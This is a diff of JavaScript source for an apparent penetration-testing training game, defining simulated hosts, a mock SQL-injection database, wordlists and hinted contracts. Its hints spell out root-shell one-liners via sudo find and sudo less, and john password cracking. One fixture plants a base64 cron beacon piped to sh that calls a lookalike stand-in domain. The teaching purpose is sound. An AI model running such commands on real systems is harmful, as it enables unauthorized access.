@@ -8,7 +8,7 @@ const passwdFile = users => F(['root:x:0:0:root:/root:/bin/bash', 'daemon:x:1:1:
 const SUID = ['/usr/bin/sudo', '/usr/bin/passwd', '/usr/bin/su', '/usr/bin/mount'];
 function linux(name, ip, o) {
   const users = Object.keys(o.users || {}).filter(u => u !== 'root');
-  const files = { '/etc/hostname': F(name + '\n'), '/etc/passwd': passwdFile(users), '/etc/shadow': F('root:!locked:20400:0:99999:7:::\n', 'root', '640'), '/etc/hosts': F(`127.0.0.1 localhost\n${ip} ${name}\n`), '/etc/os-release': F('PRETTY_NAME="Ubuntu 24.04 LTS"\nID=ubuntu\n'), '/root': D('root', '700'), '/tmp': D('root', '777'), '/etc/crontab': F('# m h dom mon dow user command\n17 *  * * *  root  run-parts /etc/cron.hourly\n') };
+  const files = { '/etc/hostname': F(name + '\n'), '/etc/passwd': passwdFile(users), '/etc/shadow': F('root:!locked:20400:0:99999:7:::\n', 'root', '640'), '/etc/hosts': F(`127.0.0.1 localhost\n${ip} ${name}\n`), '/etc/os-release': F('PRETTY_NAME="Ubuntu 24.04 LTS"\nID=ubuntu\n'), '/root': D('root', '700'), '/tmp': D('root', '777'), '/bin/bash': F('\x7fELF bash', 'root', '755'), '/etc/crontab': F('# m h dom mon dow user command\n17 *  * * *  root  run-parts /etc/cron.hourly\n') };
   for (const s of SUID) files[s] = F('\x7fELF', 'root', '4755');
   for (const u of users) files['/home/' + u] = D(u, '750');
   return { name, ip, nets: ['vpn'], ports: [], os: 'Linux', ...o, files: { ...files, ...(o.files || {}) } };
@@ -27,9 +27,8 @@ const site = (map, server = 'nginx/1.24.0') => req => {
 };
 const listing = (path, items) => page('Index of ' + path, `<h1>Index of ${path}</h1><hr><pre>\n<a href="../">../</a>\n${items.map(([n, s]) => `<a href="${n}">${n}</a>   12-Nov-2026 03:00   ${s}`).join('\n')}\n</pre><hr>`);
 
-const WORDS_WEB = 'about account admin api app archive assets auth backup bin blog cart cgi-bin config contact css data db dev docs download downloads export files forum help images img inc index.html index.php js lib login logs mail media menu news old orders phpinfo.php portal private products public readme.txt robots.txt search server-status shop sitemap.xml staging static status stats store support temp test tmp tools upload uploads user users wiki wp-admin'.split(' ');
+const WORDS_WEB = '.git/HEAD about account admin api app archive assets auth backup bin blog cart cgi-bin config contact css data db dev docs download downloads export files forum help images img inc index.html index.php js lib login logs mail media menu news old orders phpinfo.php portal private products public readme.txt robots.txt search server-status shop sitemap.xml staging static status stats store support temp test tmp tools upload uploads user users wiki wp-admin'.split(' ');
 const WORDS_PW = '123456 password 123456789 12345678 qwerty abc123 111111 iloveyou admin welcome monkey login princess dragon sunshine master football shadow baseball letmein trustno1 superman michael batman starwars hello freedom whatever passw0rd ninja mustang jordan harley ranger buster thomas tigger robert soccer hockey killer george charlie andrew michelle pepper daniel access joshua maggie ginger summer winter spring autumn london chelsea arsenal liverpool rainbow butterfly purple orange banana cookie chocolate coffee cheese biscuit pumpkin vinyl nirvana metallica bluebird finch sparrow falcon ledger account finance payroll money dollar secret computer internet server network changeme default guest letmein1 bluesky seaside harbour lantern copper silver golden diamond crystal phoenix eagle tiger panther dolphin turtle rabbit forklift trucker pallet cargo container shipping'.split(' ');
-const WORDS_BIG = [...WORDS_PW, ...'archivist curator marginalia crossfade turntable longplay bassline downbeat encore reverb'.split(' ')];
 
 // ---------- the player's own machine ----------
 function gateway(user) {
@@ -40,23 +39,25 @@ function gateway(user) {
     log += i === 117 ? `${hh}:${mm} door-2 NOTE badge printer test, code LANTERN-7734, please ignore\n` : `${hh}:${mm} door-${1 + Math.floor(r() * 4)} ${r() < .13 ? 'denied ' : 'granted'} ${names[Math.floor(r() * names.length)]}\n`;
   }
   return linux('kestrel', '10.8.0.2', {
-    nets: ['vpn', 'local'], users: { [user]: { pw: 'kestrel' } }, sudoAll: user, player: true,
+    nets: ['vpn', 'local'], laptop: 1, users: { [user]: { pw: 'kestrel' } }, sudoAll: user, player: true,
     files: {
       [h + '/welcome.txt']: F(`Welcome to Lantern Row Security.
 
-This machine is called kestrel. It is yours. Every job starts here.
-
-Three things to know:
+This is an ordinary laptop with an ordinary Linux on it. No magic
+hacker machine: the job is done with a terminal, a browser, and
+patience. Install the tools you want with "sudo apt install".
 
   1. We break into things because the owner asked us to, in writing.
-     Type "scope" on any job to see what you may touch. Everything
-     else is off limits, even when the door is open.
+     Every job says what you may touch. Everything else is off
+     limits, even when the door is open.
   2. Being noisy has a cost. The client's defenders are watching.
-     If your trace risk hits 100% they block you.
   3. The report is the product. Getting in is only half the job.
 
+Nobody will tell you which button to press. Poke around. If you are
+stuck, ask me in Messages.
+
 Some files hide. On Linux, a name that starts with a dot does not
-show in a normal listing. There is one in this folder. Find it.
+show in a normal listing. There is one in this folder.
 
 - Mags
 `, user),
@@ -77,14 +78,14 @@ const SHOP = {
   staff: { cols: ['id', 'username', 'password'], rows: [[1, 'rosa', md5('turntable-Kiln-40')], [2, 'admin', md5('vinyl2026')], [3, 'dev', md5('Xq7!mm20-pour')]] }
 };
 // Stands in for: "SELECT name, price, stock FROM products WHERE id = " + id
-function shopQuery(raw) {
-  const err = e => ({ err: e }), DB = SHOP;
+function shopQuery(raw, DB = SHOP, dbn = 'tidewheel') {
+  const err = e => ({ err: e }), t0 = Object.keys(DB)[0], N = DB[t0].cols.length - 1;
   let s = raw.replace(/\/\*.*?\*\//g, ' ').replace(/(--\s.*|--$|#.*)$/, '').trim();
   if ((s.match(/'/g) || []).length % 2) return err(`You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near '${raw.slice(raw.indexOf("'"))}' at line 1`);
   let m, rows, order;
   const ut = s.match(/^(.*?)\bunion\s+(?:all\s+)?select\s+(.*)$/i), head = (ut ? ut[1] : s).trim();
-  if (m = head.match(/^(.*?)\s*\border\s+by\s+(\w+)$/i)) { order = m[2]; if (/^\d+$/.test(order) && (+order > 3 || +order < 1)) return err(`Unknown column '${order}' in 'order clause'`); }
-  const cond = (m && order ? m[1] : head).trim(), ps = DB.products.rows;
+  if (m = head.match(/^(.*?)\s*\border\s+by\s+(\w+)$/i)) { order = m[2]; if (/^\d+$/.test(order) && (+order > N || +order < 1)) return err(`Unknown column '${order}' in 'order clause'`); }
+  const cond = (m && order ? m[1] : head).trim(), ps = DB[t0].rows;
   if (m = cond.match(/^(-?\d+)$/)) rows = ps.filter(r => r[0] === +m[1]);
   else if (m = cond.match(/^(-?\d+)\s+(and|or)\s+'?(\w+)'?\s*=\s*'?(\w+)'?$/i)) { const t = m[3] === m[4]; rows = ps.filter(r => /and/i.test(m[2]) ? r[0] === +m[1] && t : r[0] === +m[1] || t); }
   else return err(`You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near '${cond.slice(0, 40)}' at line 1`);
@@ -93,20 +94,20 @@ function shopQuery(raw) {
     kind = 'union';
     const t = ut[2].match(/^(.*?)(?:\s+from\s+([\w.]+)(?:\s+where\s+(.*?))?)?(?:\s+limit\s+\d+)?$/i), cols = []; let depth = 0, cur = '';
     for (const ch of t[1]) { if (ch === '(') depth++; if (ch === ')') depth--; if (ch === ',' && !depth) { cols.push(cur.trim()); cur = ''; } else cur += ch; } cols.push(cur.trim());
-    if (cols.length !== 3) return err('The used SELECT statements have a different number of columns');
-    let src = { cols: [], rows: [[]] }; const tn = (t[2] || '').toLowerCase().replace(/^tidewheel\./, '');
-    if (tn === 'information_schema.tables') src = { cols: ['table_name', 'table_schema'], rows: Object.keys(DB).map(k => [k, 'tidewheel']) };
-    else if (tn === 'information_schema.columns') src = { cols: ['column_name', 'table_name', 'table_schema'], rows: Object.entries(DB).flatMap(([k, v]) => v.cols.map(c => [c, k, 'tidewheel'])) };
-    else if (tn) { if (!DB[tn]) return err(`Table 'tidewheel.${t[2]}' doesn't exist`); src = DB[tn]; }
+    if (cols.length !== N) return err('The used SELECT statements have a different number of columns');
+    let src = { cols: [], rows: [[]] }; const tn = (t[2] || '').toLowerCase().replace(dbn + '.', '');
+    if (tn === 'information_schema.tables') src = { cols: ['table_name', 'table_schema'], rows: Object.keys(DB).map(k => [k, dbn]) };
+    else if (tn === 'information_schema.columns') src = { cols: ['column_name', 'table_name', 'table_schema'], rows: Object.entries(DB).flatMap(([k, v]) => v.cols.map(c => [c, k, dbn])) };
+    else if (tn) { if (!DB[tn]) return err(`Table '${dbn}.${t[2]}' doesn't exist`); src = DB[tn]; }
     if (t[3]) for (const p of t[3].split(/\s+and\s+/i)) {
       const w = p.match(/^(\w+)\s*=\s*(?:'([^']*)'|(\d+)|(database\(\)))$/i); if (!w) return err(`You have an error in your SQL syntax near '${p}' at line 1`);
       const i = src.cols.indexOf(w[1].toLowerCase()); if (i < 0) return err(`Unknown column '${w[1]}' in 'where clause'`);
-      src = { cols: src.cols, rows: src.rows.filter(r => String(r[i]) === (w[2] ?? w[3] ?? 'tidewheel')) };
+      src = { cols: src.cols, rows: src.rows.filter(r => String(r[i]) === (w[2] ?? w[3] ?? dbn)) };
     }
     let e = null; const agg = cols.some(c => /^group_concat/i.test(c));
     const val = (c, r) => {
       let q; if (/^null$/i.test(c)) return ''; if (/^-?\d+$/.test(c)) return c; if (q = c.match(/^'([^']*)'$/)) return q[1];
-      if (/^(@@version|version\(\))$/i.test(c)) return '8.0.39'; if (/^database\(\)$/i.test(c)) return 'tidewheel'; if (/^(user|current_user)\(\)$/i.test(c)) return 'shop@localhost';
+      if (/^(@@version|version\(\))$/i.test(c)) return '8.0.39'; if (/^database\(\)$/i.test(c)) return dbn; if (/^(user|current_user)\(\)$/i.test(c)) return 'web@localhost';
       if (q = c.match(/^concat\((.*)\)$/i)) return q[1].match(/'[^']*'|[^,]+/g).map(x => val(x.trim(), r)).join('');
       if (q = c.match(/^group_concat\((.*)\)$/i)) { const inner = q[1].match(/'[^']*'|[^,]+/g); return src.rows.map(x => inner.map(y => val(y.trim(), x)).join('')).join(','); }
       const i = src.cols.indexOf(c.toLowerCase()); if (i < 0) { e = `Unknown column '${c}' in 'field list'`; return ''; } return r[i];
@@ -123,14 +124,14 @@ function shopQuery(raw) {
 const HQ = [55.95, -3.19];
 const CONTRACTS = [
 { id: 'c0', title: 'Orientation', client: 'Lantern Row Security', place: 'Edinburgh', at: HQ, relay: null, pay: 200, xp: 50, skill: 'Linux command line',
-  brief: `First day. Before you touch a client's network, show me you can move around your own machine. Everything in this trade happens at a prompt: reading files, finding the odd line in a big log, joining small tools together.\n\nStart with "ls" to see what is in your folder, then "cat welcome.txt" to read.`,
+  brief: `First day. Before you touch a client's network, show me you can move around your own machine. Everything in this trade happens at a prompt: reading files, finding the odd line in a big log, joining small tools together.\n\nOpen a terminal and have a look around your home folder. There is a welcome note, a file that does not want to be seen, and 180 lines of log from our office doors.`,
   scope: { in: ['10.8.0.2  kestrel, your own machine'], out: [], note: 'You own it. Break what you like.' },
   hosts: () => [],
   obj: [
     { t: 'Read welcome.txt', why: 'cat prints a file. You will read hundreds of config files this way.', on: (e, d) => e === 'read' && /welcome\.txt$/.test(d.path), h: ['A folder listing comes first, then the file.', 'ls lists files. cat prints one.', 'cat welcome.txt'] },
     { t: 'Find and read the hidden file', why: 'Dotfiles hold settings, shell history and sometimes keys. Always list with -a.', on: (e, d) => e === 'read' && /\.clearance$/.test(d.path), h: ['Names that start with a dot are left out of a normal listing.', 'ls has a flag that shows all files: -a', 'ls -a then cat .clearance'] },
-    { t: 'Find the badge code in training/door.log and submit it', why: 'grep pulls the lines you want out of a file of any size. It is the tool you will use most.', answer: () => 'LANTERN-7734', h: ['The code sits on a line that says NOTE.', 'grep WORD FILE prints only the lines that contain WORD.', 'grep NOTE training/door.log then submit LANTERN-7734'] },
-    { t: 'Count the denied entries in door.log and submit the number', why: 'Counting events is how you tell a typo from an attack. Joining tools with | is the heart of the Unix shell.', answer: g => String(doorLog(g.user).split('\n').filter(l => /denied/.test(l)).length), h: ['You could count by hand. Do not count by hand.', 'grep has -c to count matching lines, or pipe grep into wc -l.', 'grep -c denied training/door.log then submit the number'] }
+    { t: 'The badge code hidden in training/door.log', why: 'grep pulls the lines you want out of a file of any size. It is the tool you will use most.', answer: () => 'LANTERN-7734', h: ['The code sits on a line that says NOTE.', 'grep WORD FILE prints only the lines that contain WORD.', 'grep NOTE training/door.log then submit LANTERN-7734'] },
+    { t: 'How many entries in door.log were denied?', why: 'Counting events is how you tell a typo from an attack. Joining tools with | is the heart of the Unix shell.', answer: g => String(doorLog(g.user).split('\n').filter(l => /denied/.test(l)).length), h: ['You could count by hand. Do not count by hand.', 'grep has -c to count matching lines, or pipe grep into wc -l.', 'grep -c denied training/door.log then submit the number'] }
   ],
   quiz: [
     { q: 'What makes a penetration test legal?', a: ['Written permission from the owner, with a defined scope', 'Using only free and open source tools', 'Telling the owner after you find something', 'Not taking any files'], w: 'Authorization has to come first. Without it, the same commands are a crime in most countries, even if you meant well.' },
@@ -149,7 +150,7 @@ const CONTRACTS = [
     linux('clinic', '10.20.1.9', { oos: 'Harbour Dental', ports: [[445, 'smb', 'Samba']] })
   ],
   obj: [
-    { t: 'Read the rules of engagement with scope', why: 'You now know what you may touch. The clinic is one digit away and scanning it would be an offence.', on: e => e === 'scope', h: ['Mags told you the command in the welcome file.', 'Type scope.', 'scope'] },
+    { t: 'Know the rules of engagement', why: 'You now know what you may touch. The clinic is one digit away and scanning it would be an offence.', on: e => e === 'scope', h: ['Mags told you the command in the welcome file.', 'Type scope.', 'scope'] },
     { t: 'Scan the server and identify the service versions', why: 'Each open port is a program waiting for strangers. The version tells you which known problems to look up.', on: (e, d) => e === 'scan' && d.ip === '10.20.1.5' && d.sv, h: ['You need a port scanner.', 'nmap finds open ports. Add -sV to ask each service what it is.', 'nmap -sV 10.20.1.5'] },
     { t: 'Log in to the FTP service without an account', why: 'Anonymous FTP was built for public downloads. Left on by accident, it is an unlocked door.', on: (e, d) => e === 'login' && d.svc === 'ftp', h: ['Old FTP servers often accept a guest name.', 'Connect with ftp ADDRESS and use the name anonymous.', 'ftp 10.20.1.5 then name anonymous, and just press Enter for the password'] },
     { t: 'Download the file that should not be public, and read it', why: 'Over 4,000 people have their name, email and phone exposed. This is the proof your report needs. In real life you would take one row, not the lot.', on: (e, d) => e === 'read' && /patrons_export/.test(d.path) && d.host === '10.8.0.2', h: ['List the files on the FTP server.', 'Inside ftp: ls, then get FILENAME, then bye. Read it on your own machine.', 'get patrons_export.csv then bye then cat patrons_export.csv'] }
@@ -202,7 +203,7 @@ const CONTRACTS = [
     { t: 'Identify what kind of hash okoro has', why: 'MD5 is 32 hex characters. It was designed to be fast, which is exactly wrong for passwords.', on: (e, d) => e === 'hashid' && d.type === 'md5', h: ['Look at the file, then ask a tool what the long string is.', 'hashid takes one hash. Copy the part after the colon.', () => 'hashid ' + md5('finch')] },
     { t: 'Crack at least three accounts with a wordlist', why: 'A laptop with a graphics card tries billions of MD5 guesses a second. Any password on a public list falls at once.', on: (e, d, g) => (e === 'crack' && g.cracked.size >= 3), h: ['Hash every word on a list and compare.', 'john takes --wordlist=FILE and the hash file. The password list is in /usr/share/wordlists.', 'john --wordlist=/usr/share/wordlists/passwords.txt ~/work/finch/hashes.txt'] },
     { t: 'Crack marrow, whose password follows the company policy', why: 'Finch2026! passes every policy rule and falls in a second, because people satisfy rules in the same few ways: a capital first, a year, then a symbol.', on: (e, d) => e === 'crack' && d.pw === 'Finch2026!', h: ['The word list has plain words. People add a capital, a year and a symbol.', 'john can bend each word into common variations with --rules.', 'john --wordlist=/usr/share/wordlists/passwords.txt --rules ~/work/finch/hashes.txt'] },
-    { t: 'Which username did not fall? Submit it', why: 'ivers is on bcrypt, which is slow on purpose and salted. At a few guesses a second even a modest password can hold.', answer: () => 'ivers', h: ['Compare the cracked list with the file.', 'john --show FILE lists what you have. One hash starts with $2b$.', 'submit ivers'] }
+    { t: 'Which username did not fall?', why: 'ivers is on bcrypt, which is slow on purpose and salted. At a few guesses a second even a modest password can hold.', answer: () => 'ivers', h: ['Compare the cracked list with the file.', 'john --show FILE lists what you have. One hash starts with $2b$.', 'submit ivers'] }
   ],
   quiz: [
     { q: 'belle and priya have identical hashes. Why is that bad?', a: ['No salt: the same password always gives the same hash', 'They share a computer', 'MD5 has run out of values', 'One of them copied the other'], w: 'A salt is random data mixed in per user. It makes equal passwords look different and defeats precomputed tables.' },
@@ -284,8 +285,8 @@ const CONTRACTS = [
     { t: 'Log in as the student', why: 'You are inside, but with almost no power. The next step is always the same: look around.', on: (e, d) => e === 'login' && d.user === 'student', h: ['The brief has all you need.', 'ssh USER@ADDRESS', 'ssh student@10.60.2.7 with password foxglove-lab'] },
     { t: 'Find out what you may run as root', why: 'sudo lets chosen users run chosen commands as root. The list is the first thing to check on any Linux machine.', on: (e, d) => e === 'sudol' && d.user === 'student', h: ['One command borrows the administrator\'s power. Ask it what you are allowed.', 'sudo has a flag that lists your rights: -l', 'sudo -l'] },
     { t: 'Turn that permission into a root shell', why: 'find can run other programs with -exec. Started by sudo, it runs them as root. The site GTFOBins catalogues dozens of tools like this.', on: (e, d) => e === 'root' && d.host === '10.60.2.7', h: ['find is harmless until you remember that it can run commands on what it finds.', 'find has -exec COMMAND \\; and COMMAND can be a shell.', 'sudo find . -exec /bin/sh \\; -quit'] },
-    { t: 'Read /root/proof.txt and submit the code', why: 'Testers agree on a harmless proof file so nobody has to touch real data.', answer: () => 'FOXGLOVE-ROOT-5519', h: ['Only root can open that folder. You are root now.', 'cat the file, then submit the code on its first line.', 'cat /root/proof.txt then submit FOXGLOVE-ROOT-5519'] },
-    { t: 'There is a second way up. Submit the path of the script that root runs and anyone can edit', why: 'Whoever can edit a script that root runs is root by tomorrow morning. Good testers do not stop at the first way in.', answer: () => '/opt/backup/nightly.sh', h: ['Root runs some jobs on a schedule. Where is the schedule kept?', 'Read /etc/crontab, then check the script\'s permissions with ls -l. Or search with find / -type f -perm -o+w', 'cat /etc/crontab then ls -l /opt/backup then submit /opt/backup/nightly.sh'] }
+    { t: 'The code in /root/proof.txt', why: 'Testers agree on a harmless proof file so nobody has to touch real data.', answer: () => 'FOXGLOVE-ROOT-5519', h: ['Only root can open that folder. You are root now.', 'cat the file, then submit the code on its first line.', 'cat /root/proof.txt then submit FOXGLOVE-ROOT-5519'] },
+    { t: 'There is a second way up: the path of a script that root runs and anyone can edit', why: 'Whoever can edit a script that root runs is root by tomorrow morning. Good testers do not stop at the first way in.', answer: () => '/opt/backup/nightly.sh', h: ['Root runs some jobs on a schedule. Where is the schedule kept?', 'Read /etc/crontab, then check the script\'s permissions with ls -l. Or search with find / -type f -perm -o+w', 'cat /etc/crontab then ls -l /opt/backup then submit /opt/backup/nightly.sh'] }
   ],
   quiz: [
     { q: 'Why is "sudo find" dangerous?', a: ['find can launch any program, so it launches a root shell', 'find is slow on large disks', 'find shows hidden files', 'find changes file permissions by default'], w: 'Many everyday tools can start others: vim, less, awk, tar. Granting one is often granting them all.' },
@@ -308,10 +309,10 @@ const CONTRACTS = [
     return [linux('tickets', '10.70.3.11', { dns: 'tickets.copperline.example', users: { analyst: { pw: 'night-shift' }, curator: { pw: 'amber-room-1' }, ticketing: { pw: 'ticketing' } }, ports: [[22, 'ssh', 'OpenSSH 9.6p1 Ubuntu'], [80, 'http', 'nginx 1.24.0']], web: site({ '/': page('Copperline tickets', '<h1>Book a visit</h1>') }),
       files: { '/var/log/auth.log': F(a), '/etc/cron.d/logrotate': F('0 0 * * * root /usr/sbin/logrotate /etc/logrotate.conf\n'), '/etc/cron.d/sysupdate': F(`# system update helper\n*/15 * * * * root echo ${b64e(beacon)} | base64 -d | sh\n`), '/etc/cron.d/tickets-cleanup': F('15 4 * * * ticketing /srv/tickets/cleanup.sh\n'), '/home/analyst/handover.txt': F('Alarm at 02:23: new file under /etc/cron.d. Nobody on shift made it.\nCurator logs in from 10.70.3.40 every evening, that is normal.\n', 'analyst') } })]; },
   obj: [
-    { t: 'Which address made the most failed logins? Submit it', why: 'One failure is a typo. Over a hundred in ten minutes is a password-guessing attack. That pipeline works on any log.', answer: () => '203.0.113.77', h: ['Failed logins are in /var/log/auth.log. More than one address appears.', 'Pull the failures with grep, keep only the addresses with grep -oE, then sort | uniq -c | sort -rn to rank them.', `grep Failed /var/log/auth.log | grep -oE "[0-9]+\\.[0-9]+\\.[0-9]+\\.[0-9]+" | sort | uniq -c | sort -rn then submit 203.0.113.77`] },
-    { t: 'Which account did they get into? Submit the username', why: 'The password for ticketing was "ticketing". Guessing 140 times was more than enough.', answer: () => 'ticketing', h: ['Guessing stops when it works. What does a success look like in this log?', 'Search for Accepted lines from the attacker\'s address.', 'grep Accepted /var/log/auth.log | grep 203.0.113.77 then submit ticketing'] },
-    { t: 'What file did they plant so they could come back? Submit its full path', why: 'This is persistence. Changing the password would not have removed them.', answer: () => '/etc/cron.d/sysupdate', h: ['Look at what happened in the log straight after they got in.', 'The sudo line in auth.log shows the command. Scheduled jobs live in /etc/cron.d.', 'grep sudo /var/log/auth.log then submit /etc/cron.d/sysupdate'] },
-    { t: 'Decode the planted job and submit the domain it calls', why: 'Base64 is a costume, not a lock. The domain has a 1 where the l should be, which is a lookalike. Now the museum can block it and search for other machines that called it.', answer: () => 'cdn.copper1ine-updates.example', h: ['The job hides its real command as a long string of letters.', 'That is base64. echo STRING | base64 -d turns it back. Do not pipe it to sh!', () => `echo ${b64e('curl -s http://cdn.copper1ine-updates.example/check')} | base64 -d then submit cdn.copper1ine-updates.example`] }
+    { t: 'Which address made the most failed logins?', why: 'One failure is a typo. Over a hundred in ten minutes is a password-guessing attack. That pipeline works on any log.', answer: () => '203.0.113.77', h: ['Failed logins are in /var/log/auth.log. More than one address appears.', 'Pull the failures with grep, keep only the addresses with grep -oE, then sort | uniq -c | sort -rn to rank them.', `grep Failed /var/log/auth.log | grep -oE "[0-9]+\\.[0-9]+\\.[0-9]+\\.[0-9]+" | sort | uniq -c | sort -rn then submit 203.0.113.77`] },
+    { t: 'Which account did they get into?', why: 'The password for ticketing was "ticketing". Guessing 140 times was more than enough.', answer: () => 'ticketing', h: ['Guessing stops when it works. What does a success look like in this log?', 'Search for Accepted lines from the attacker\'s address.', 'grep Accepted /var/log/auth.log | grep 203.0.113.77 then submit ticketing'] },
+    { t: 'What file did they plant so they could come back? Full path', why: 'This is persistence. Changing the password would not have removed them.', answer: () => '/etc/cron.d/sysupdate', h: ['Look at what happened in the log straight after they got in.', 'The sudo line in auth.log shows the command. Scheduled jobs live in /etc/cron.d.', 'grep sudo /var/log/auth.log then submit /etc/cron.d/sysupdate'] },
+    { t: 'Which domain does the planted job call?', why: 'Base64 is a costume, not a lock. The domain has a 1 where the l should be, which is a lookalike. Now the museum can block it and search for other machines that called it.', answer: () => 'cdn.copper1ine-updates.example', h: ['The job hides its real command as a long string of letters.', 'That is base64. echo STRING | base64 -d turns it back. Do not pipe it to sh!', () => `echo ${b64e('curl -s http://cdn.copper1ine-updates.example/check')} | base64 -d then submit cdn.copper1ine-updates.example`] }
   ],
   quiz: [
     { q: 'What should happen first, now that you know?', a: ['Isolate the server and keep a copy of the evidence', 'Delete the cron file and carry on', 'Hack the attacker back', 'Reinstall at once and wipe the disk'], w: 'Contain, preserve, then clean. Wiping first destroys the answers. Hacking back is illegal in most places.' },
@@ -339,7 +340,7 @@ const CONTRACTS = [
     { t: 'Get a login shell on the edge server', why: 'A private key is a password in a file. It was sitting on a forgotten web server.', on: (e, d) => e === 'login' && d.host === '10.80.1.10', h: ['The odd port is a web server. Look for folders that are not linked.', 'gobuster on port 18080, download the key with curl -o, chmod 600 it, then ssh -i KEY.', 'curl -o key http://10.80.1.10:18080/tools/deploy_key then chmod 600 key then ssh -i key deploy@10.80.1.10'] },
     { t: 'From the edge server, find the warehouse server', why: 'This is pivoting. You see the internal network through a machine that is already on it, using only what is installed there.', on: (e, d) => e === 'http' && d.ip === '172.16.9.25', h: ['Which machines does this one know about? There is no nmap here.', 'Read /etc/hosts or run ip neigh. Test a port with nc -zv ADDRESS PORT, then curl it.', 'cat /etc/hosts then curl http://172.16.9.25/'] },
     { t: 'Recover working credentials for the warehouse', why: 'The export was "internal only", so nobody protected it. Inside is not the same as safe.', on: (e, d) => e === 'login' && d.host === '172.16.9.25', h: ['The yard board links to a data export. You know that kind of hash.', 'Copy the svc_yard hash to a file on kestrel, crack it with john --rules, then ssh onward from edge.', 'curl http://172.16.9.25/export/accounts.sql then crack it on kestrel, then from edge: ssh svc_yard@172.16.9.25 with password Forklift2025!'] },
-    { t: 'Become root and submit the code in /root/proof.txt', why: 'less can start a shell with !sh, and sudo ran less as root. That is the whole chain: a forgotten port, a stray key, a weak hash, a loose sudo rule.', answer: () => 'HALCYON-ROOT-0098', h: ['Same first question as at Foxglove.', 'sudo -l shows one allowed command: a pager. Pagers can start other programs.', 'sudo less /var/log/yard.log then at the : prompt type !sh then cat /root/proof.txt'] }
+    { t: 'The code in /root/proof.txt on the warehouse server', why: 'less can start a shell with !sh, and sudo ran less as root. That is the whole chain: a forgotten port, a stray key, a weak hash, a loose sudo rule.', answer: () => 'HALCYON-ROOT-0098', h: ['Same first question as at Foxglove.', 'sudo -l shows one allowed command: a pager. Pagers can start other programs.', 'sudo less /var/log/yard.log then at the : prompt type !sh then cat /root/proof.txt'] }
   ],
   quiz: [
     { q: 'What is the most useful way to report this?', a: ['As one attack path, with each link and its fix', 'As a list of commands you ran', 'As one critical bug: less', 'As a score out of ten'], w: 'Each link looks minor alone. The story shows the client why all of them matter, and where to cut first.' },
@@ -353,9 +354,12 @@ const UPGRADES = [
   { id: 'cpu', name: 'Faster processor', cost: 700, d: 'Scans and cracking finish in half the time.' },
   { id: 'quiet', name: 'Quiet timing profile', cost: 1200, d: 'Everything you run raises trace risk 40% less.' },
   { id: 'cool', name: 'Second exit address', cost: 1600, d: 'Trace risk fades twice as fast.' },
-  { id: 'gpu', name: 'Graphics card', cost: 2400, d: 'Cracking is near instant. bcrypt still does not care.' }
+  { id: 'gpu', name: 'Graphics card', cost: 2400, d: 'Cracking is near instant. bcrypt still does not care.' },
+  { id: 'amber', theme: 1, name: 'Amber screen', cost: 1500, d: 'A warm 1980s terminal look.' },
+  { id: 'ice', theme: 1, name: 'Ice screen', cost: 3000, d: 'Cold blue on black.' },
+  { id: 'rose', theme: 1, name: 'Rose screen', cost: 5000, d: 'For people who have earned it.' }
 ];
-const RANKS = [[0, 'Provisional'], [50, 'Trainee'], [150, 'Junior tester'], [400, 'Tester'], [800, 'Consultant'], [1400, 'Senior consultant'], [2000, 'Principal']];
+const RANKS = [[0, 'Provisional'], [50, 'Trainee'], [150, 'Junior tester'], [400, 'Tester'], [800, 'Consultant'], [1400, 'Senior consultant'], [2000, 'Principal'], [3500, 'Partner'], [6000, 'Red team lead'], [10000, 'Legend']];
 
 // ---------- field manual ----------
 const MANUAL = [
